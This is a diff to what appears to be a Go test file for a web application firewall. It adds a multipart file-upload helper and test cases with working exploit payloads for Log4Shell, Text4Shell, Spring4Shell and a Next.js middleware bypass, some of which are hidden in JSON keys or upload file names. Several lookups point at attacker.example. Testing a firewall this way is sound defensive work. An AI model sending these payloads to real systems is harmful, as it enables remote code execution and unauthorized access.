@@ -51,6 +51,16 @@ func multipartSample(header map[string]string, uri, boundary string, parts [][2]
 	return s
 }
 
+// multipartFileSample uploads one file named filename.
+func multipartFileSample(uri, filename string) gateway.WAFSample {
+	const boundary = "----gregaleUpload"
+	body := "--" + boundary + "\r\nContent-Disposition: form-data; name=\"file\"; filename=\"" + filename + "\"\r\n" +
+		"Content-Type: image/png\r\n\r\nPNG\r\n--" + boundary + "--\r\n"
+	s := emergencySample(nil, uri, body)
+	s.Header.Set("Content-Type", "multipart/form-data; boundary="+boundary)
+	return s
+}
+
 func jsonSample(uri, body string) gateway.WAFSample {
 	s := emergencySample(nil, uri, body)
 	s.Header.Set("Content-Type", "application/json")
@@ -173,12 +183,19 @@ func emergencyLibraryAttacks() map[string]emergencyAttack {
 		"log4shell html entity":     {emergencySample(nil, "/c", "comment="+q("$&lbrace;jndi:ldap://x/a}")), "GM-0001"},
 		"log4shell double encoded":  {emergencySample(nil, "/?q=%2524%257Bjndi:ldap://x/a%257D", ""), "GM-0001"},
 		"text4shell url lookup":     {emergencySample(nil, "/render?tpl="+q("${url:UTF-8:https://attacker.example/x}"), ""), "GM-0003"},
-		"text4shell json escape":    {jsonSample("/render", `{"tpl":"\u0024\u007bscript:javascript:java.lang.Runtime.getRuntime().exec('id')}"}`), "GM-0003"},
-		"spring4shell":              {emergencySample(nil, "/greeting", "class.module.classLoader.resources.context.parent.pipeline.first.pattern=%25%7Bc2%7Di&x=1"), "GM-0002"},
-		"spring4shell query":        {emergencySample(nil, "/greeting?class.module.classLoader.URLs%5B0%5D=0", ""), "GM-0002"},
-		"text4shell":                {emergencySample(nil, "/render?tpl="+q("${script:javascript:java.lang.Runtime.getRuntime().exec('id')}"), ""), "GM-0003"},
-		"text4shell header":         {emergencySample(map[string]string{"X-Template": "${dns:address|attacker.example}"}, "/", ""), "GM-0003"},
-		"next middleware bypass":    {emergencySample(map[string]string{"X-Middleware-Subrequest": "middleware:middleware:middleware:middleware:middleware"}, "/admin", ""), "GM-0004"},
+		// Lookups in a JSON key or an upload's file name reach a logger as
+		// often as values do (ADR-20261202210153 amendment 9).
+		"log4shell json key":           {jsonSample("/api/login", `{"${jndi:ldap://x/a}":"1"}`), "GM-0001"},
+		"log4shell nested json key":    {jsonSample("/api/login", `{"user":{"${${lower:j}ndi:ldap://x/a}":1}}`), "GM-0001"},
+		"log4shell form key":           {emergencySample(nil, "/c", q("${jndi:ldap://x/a}")+"=1"), "GM-0001"},
+		"log4shell multipart filename": {multipartFileSample("/upload", "${jndi:ldap://x/a}.png"), "GM-0001"},
+		"text4shell json key":          {jsonSample("/render", `{"${script:javascript:1}":"x"}`), "GM-0003"},
+		"text4shell json escape":       {jsonSample("/render", `{"tpl":"\u0024\u007bscript:javascript:java.lang.Runtime.getRuntime().exec('id')}"}`), "GM-0003"},
+		"spring4shell":                 {emergencySample(nil, "/greeting", "class.module.classLoader.resources.context.parent.pipeline.first.pattern=%25%7Bc2%7Di&x=1"), "GM-0002"},
+		"spring4shell query":           {emergencySample(nil, "/greeting?class.module.classLoader.URLs%5B0%5D=0", ""), "GM-0002"},
+		"text4shell":                   {emergencySample(nil, "/render?tpl="+q("${script:javascript:java.lang.Runtime.getRuntime().exec('id')}"), ""), "GM-0003"},
+		"text4shell header":            {emergencySample(map[string]string{"X-Template": "${dns:address|attacker.example}"}, "/", ""), "GM-0003"},
+		"next middleware bypass":       {emergencySample(map[string]string{"X-Middleware-Subrequest": "middleware:middleware:middleware:middleware:middleware"}, "/admin", ""), "GM-0004"},
 		"react2shell multipart": {multipartSample(map[string]string{"Next-Action": "x"}, "/", "----WebKitFormBoundaryx8jO2oVc6SWP3Sad",
 			[][2]string{{"0", rscBody}, {"1", `"$@0"`}}), "GM-0005"},
 	}
